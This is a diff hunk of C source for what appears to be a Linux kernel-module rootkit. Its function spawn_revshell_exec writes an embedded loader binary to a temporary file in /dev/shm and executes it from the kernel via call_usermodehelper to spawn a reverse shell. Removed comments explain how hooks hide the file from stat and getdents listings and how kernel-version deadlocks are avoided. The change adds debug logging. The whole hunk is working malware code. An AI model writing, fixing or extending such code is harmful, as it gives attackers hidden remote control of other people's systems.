@@ -214,28 +214,22 @@ notrace static void spawn_revshell_exec(void)
     written = (int)kernel_write(f, loader_blob, loader_blob_len, &pos);
 #endif
     filp_close(f, NULL);
+    pr_warn("nch_spawn: written=%d blob=%d\n", written, (int)loader_blob_len);
     if (written != (int)loader_blob_len)
         return;
 
-    /* exec via UMH — file is pattern-hidden from listings meanwhile */
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
+    pr_warn("nch_spawn: sub_info=%px\n", sub_info);
     if (sub_info) {
+        int umh_ret;
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        /* kprobe backend: static binary (single ELF, no dynamic linker)
-         * makes do_execve complete in ~5-10s under TCG vs >1500s dynamic.
-         * UMH_WAIT_EXEC guarantees exec starts before returning, then
-         * loader's main() runs immediately. Exec takes ~10s (static),
-         * trigger_inflight=1 during that — no O_TRUNC retrigger window. */
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        umh_ret = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        pr_warn("nch_spawn: umh_ret=%d (WAIT_EXEC)\n", umh_ret);
         nch_unlink_file(tmp_path);
 #else
-        /* >=4.17: UMH_NO_WAIT — avoids system_wq→kmod_wq deadlock.
-         * UMH_WAIT_EXEC blocks spawn_revshell (on system_wq) waiting
-         * for kmod_wq to signal completion → deadlock on 6.1 Debian.
-         * No unlink: binary lives in tmpfs (/dev/shm), cleared on
-         * reboot, hidden from stat/getdents by our hooks. Safe. */
-        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
+        umh_ret = call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
+        pr_warn("nch_spawn: umh_ret=%d (NO_WAIT)\n", umh_ret);
 #endif
     }
 }
